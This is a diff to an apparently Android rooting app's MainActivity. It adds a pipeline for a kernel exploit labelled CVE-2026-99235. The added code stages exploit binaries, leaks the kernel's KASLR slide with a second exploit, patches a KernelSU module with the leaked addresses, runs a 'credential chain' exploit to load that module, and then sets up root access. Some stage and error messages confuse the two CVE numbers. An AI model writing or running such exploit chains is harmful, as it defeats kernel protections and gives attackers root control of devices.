@@ -527,6 +527,8 @@ public final class MainActivity extends ComponentActivity implements UiActions {
                 runCve98260Pipeline(kernel);
             } else if (route == ExploitChoice.CVE_99491) {
                 runCve99491Pipeline(kernel);
+            } else if (route == ExploitChoice.CVE_99235) {
+                runCve99235Pipeline(kernel);
             } else {
                 runCve98260Pipeline(kernel);
             }
@@ -1296,6 +1298,72 @@ public final class MainActivity extends ComponentActivity implements UiActions {
         stage("初始化 " + manager.getDisplayName() + " 用户态");
         String grant = initializeKernelSU();
         log(grant.trim());
+    }
+
+    private void runCve99235Pipeline(String kernel) throws Exception {
+        SupportedKernelSpec spec = SupportedKernels.find(kernel);
+        if (spec == null || !spec.getRoutes().contains(ExploitChoice.CVE_99235))
+            throw new IllegalStateException("当前内核不支持 CVE-2026-99235：" + kernel);
+        if (spec.getProfileAsset().isEmpty())
+            throw new IllegalStateException("当前内核缺少 99235 profile：" + kernel);
+
+        stage("准备 CVE-2026-99235 组件");
+        String buildLabel = spec.getExpAsset().startsWith("exp/")
+                ? spec.getExpAsset().substring(4) : "";
+        if (buildLabel.isEmpty())
+            throw new IllegalStateException("99491 slide 资产配置缺失：" + kernel);
+        String symsAsset = manager.getSymsDir() + "/" + buildLabel + ".txt";
+        String lkmAsset = manager.getLkmDir() + "/" + buildLabel + "-pgoff.ko";
+        stageAsset("exp99235", WORK + "/exp99235", "755");
+        stageAsset(spec.getProfileAsset(), WORK + "/profile-99235", "644");
+        stageAsset(spec.getExpAsset(), WORK + "/exp125", "755");
+        stageAsset("ko_patch", WORK + "/ko_patch", "755");
+        stageAsset(symsAsset, WORK + "/ko_syms-125.txt", "644");
+        stageAsset(lkmAsset, WORK + "/ksu-template-125.ko", "644");
+
+        stage("CVE-2026-99491 KASLR slide");
+        String slideOut = shell("cd " + WORK + " && ./exp125 --stage slide --no-avc 2>&1");
+        logImportantLines(slideOut, "");
+        long slide = parseCve99235Slide(slideOut);
+        if (slide < 0)
+            throw new IllegalStateException("PGS 99491 slide 泄漏失败，无法启动 99235");
+        log("99235 slide=0x" + Long.toHexString(slide));
+
+        stage("补丁 " + manager.getDisplayName() + " 模块");
+        String patchOut = shell("cd " + WORK
+                + " && ./ko_patch ksu-template-125.ko ksu-patched-125.ko ko_syms-125.txt "
+                + "0x" + Long.toHexString(slide) + " '" + kernel + "' 2>&1");
+        logImportantLines(patchOut, "");
+        if (!patchOut.contains("PATCHED=") || patchOut.contains("MISSING=0") == false)
+            throw new IllegalStateException("ko_patch 失败：" + patchOut.trim());
+
+        stage("执行 CVE-2026-99235 凭证链");
+        String out = shell("cd " + WORK
+                + " && CVE99235_PROFILE=" + WORK + "/profile-99235"
+                + " CVE99235_RELEASE='" + kernel + "'"
+                + " CVE99235_CPU=0"
+                + " CVE99235_KO=" + WORK + "/ksu-patched-125.ko"
+                + " ./exp99235 0x" + Long.toHexString(slide) + " 2>&1");
+        logImportantLines(out, "");
+        if (!out.contains("finit_module=0"))
+            throw new IllegalStateException("CVE-2026-99235 模块加载失败");
+
+        stage("初始化 " + manager.getDisplayName() + " 用户态");
+        String grant = initializeKernelSU();
+        log(grant.trim());
+    }
+
+    private long parseCve99235Slide(String text) {
+        for (String line : text.split("\\r?\\n")) {
+            String s = line.trim();
+            if (!s.startsWith("[*] slide=0x")) continue;
+            try {
+                return Long.parseUnsignedLong(
+                        s.substring("[*] slide=0x".length()), 16);
+            } catch (NumberFormatException ignored) {
+            }
+        }
+        return -1;
     }
 
     private void showRootReady() {
